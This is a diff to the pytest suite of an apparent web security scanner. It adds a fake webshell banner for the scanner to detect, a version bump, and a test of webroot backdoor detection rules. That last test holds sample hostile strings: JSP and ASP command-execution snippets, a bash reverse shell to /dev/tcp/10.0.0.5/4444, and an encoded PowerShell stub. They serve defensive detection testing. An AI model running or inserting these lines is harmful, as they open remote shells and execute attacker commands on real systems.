@@ -145,7 +145,10 @@ def local_server():
             self.send_response(200)
             self.send_header("Access-Control-Allow-Origin", "*")
             self.end_headers()
-            self.wfile.write(b"ok")
+            if self.path.startswith("/shell.php"):
+                self.wfile.write(b"FilesMan WSO 2.5")
+            else:
+                self.wfile.write(b"ok")
 
         def log_message(self, *a):
             return
@@ -164,6 +167,15 @@ def test_basic_and_advanced_scans_work_without_any_key(local_server):
     adv = desk.scan_host(f"http://127.0.0.1:{port}", advanced=True)
     assert any("Wildcard CORS" in f["title"] for f in adv["findings"])
     assert any(p["port"] == port for p in adv["open_ports"])
+    assert {basic["mode"], adv["mode"]} == {"basic", "deep"}
+
+
+def test_deep_scan_detects_remote_webshell_marker(local_server):
+    report = desk.scan_host(f"http://127.0.0.1:{local_server}", profile="deep")
+    titles = [finding["title"] for finding in report["findings"]]
+    assert "Possible webshell exposed at /shell.php" in titles
+    shell = next(f for f in report["findings"] if f["title"].startswith("Possible webshell"))
+    assert shell["severity"] == "critical"
 
 
 @pytest.fixture()
@@ -366,7 +378,7 @@ def test_branded_report_variants_and_current_desktop_version():
     assert "recommendation" not in scan_only.lower()
     assert "Configure a restrictive policy" in full
     assert "Configure a restrictive policy" not in no_recommendation
-    assert desk.APP_VERSION == "4.11.0"
+    assert desk.APP_VERSION == "4.12.0"
     assert b"CRITICAL" in desk.render_pdf_report(report, "scan_only")
 
 
@@ -456,3 +468,18 @@ def test_scan_history_profiles_and_project_round_trip(tmp_path):
     assert desk.list_scan_profiles(tmp_path) == []
     desk.save_scan_profile(report, directory=tmp_path)
     assert desk.clear_scan_history(tmp_path) == 1
+
+
+def test_webroot_agent_detects_jsp_asp_and_backdoor_indicators():
+    from agent import cybersoft_shield_agent as agent
+    text = "\n".join([
+        'Runtime.getRuntime().exec(request.getParameter("cmd"));',
+        'eval request("cmd")',
+        "bash -i >& /dev/tcp/10.0.0.5/4444 0>&1",
+        "powershell -enc " + "A" * 60,
+    ])
+    titles = {title for _sev, title, pattern, _rec in agent.RULES if pattern.search(text)}
+    assert any("JSP" in title for title in titles)
+    assert any("ASP" in title for title in titles)
+    assert any("Reverse-shell" in title for title in titles)
+    assert any("PowerShell" in title for title in titles)
